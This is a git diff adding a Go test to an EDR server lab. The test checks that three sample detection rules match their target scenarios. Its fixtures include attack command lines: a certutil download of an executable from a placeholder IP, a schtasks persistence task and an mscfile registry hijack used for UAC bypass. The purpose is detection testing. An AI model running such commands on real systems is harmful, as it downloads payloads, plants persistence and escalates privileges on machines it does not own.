@@ -20,6 +20,7 @@ import (
 	uplinkv1 "github.com/duongbui234/edr-server-go/gen/edr/lab/uplink/v1"
 	"github.com/duongbui234/edr-server-go/internal/contract/alertcontract"
 	"github.com/duongbui234/edr-server-go/internal/contract/eventstorecontract"
+	"github.com/duongbui234/edr-server-go/internal/detectionengine"
 	"github.com/duongbui234/edr-server-go/internal/eventread"
 	"github.com/duongbui234/edr-server-go/internal/pipe"
 )
@@ -160,6 +161,30 @@ func eventIDs(rows ...scanRow) []string {
 	}
 	slices.Sort(out)
 	return out
+}
+
+// Ba luật mẫu của lab bắt đúng kịch bản của mình (LLD 06.16 mục 3.4) và không bắt
+// lệnh gần giống. Luật mscfile chỉ thấy khoá được ghi bằng dòng lệnh: Agent không thu
+// registry, và mô tả luật phải nói điều đó cho người trực.
+func TestSampleRulesMatchTheirScenarios(t *testing.T) {
+	t.Parallel()
+	lab := newScanLab(t)
+	certutil := lab.process(t, `certutil.exe -urlcache -split -f http://192.0.2.7/a.exe`, nil)
+	schtasks := lab.process(t, `SCHTASKS.EXE /Create /tn Updater /tr C:\Users\Public\a.exe /sc minute`, nil)
+	query := lab.process(t, `schtasks /query /fo LIST`, nil)
+	mscfile := lab.process(t, `reg add HKCU\Software\Classes\mscfile\shell\open\command /d C:\a.exe /f`, nil)
+	msc := lab.process(t, `mmc.exe C:\Windows\System32\eventvwr.msc`, nil)
+	lab.put(t, certutil, schtasks, query, mscfile, msc)
+
+	rules := detectionengine.SampleRules()
+	require.Len(t, rules, 3)
+	var programs []pipe.Program
+	for _, r := range rules {
+		programs = append(programs, program(t, r.Query, r.EntityFields...))
+	}
+	got := matched(lab.scan(t, noHolds(), lab.second(0), 100, programs...), len(programs))
+	require.Equal(t, [][]string{eventIDs(certutil), eventIDs(schtasks), eventIDs(mscfile)}, got)
+	require.Contains(t, rules[2].Description, "Chỉ bắt được một phần", "giới hạn phải ghi ngay trong mô tả luật")
 }
 
 // Mỗi truy vấn khớp đúng những sự kiện mà người viết luật mong đợi. Các truy vấn
